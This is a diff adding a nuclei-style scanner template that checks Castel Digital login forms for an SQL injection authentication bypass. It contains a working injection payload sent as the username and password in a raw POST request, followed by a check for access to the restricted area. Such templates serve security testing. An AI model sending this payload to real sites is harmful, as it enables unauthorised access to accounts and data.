@@ -1,0 +1,44 @@
+id: castel-digital-sqli
+name: Castel Digital - Authentication Bypass
+author: s4e-io
+severity: high
+description: SQL Injection vulnerability in Castel Digital login forms.
+tags:
+- sqli
+- auth-bypass
+- castel
+- vuln
+- nuclei
+references:
+- https://www.casteldigital.com.br/
+- https://cxsecurity.com/issue/WLB-2024050032
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /restrito/login/sub/ HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    username=x%27%3D%27x%27or%27x&password=x%27%3D%27x%27or%27x'
+  - 'GET /restrito/ HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body_2, "Banner")
+    - contains(body_2, "Construtoras")
+  - type: status
+    status:
+    - 200
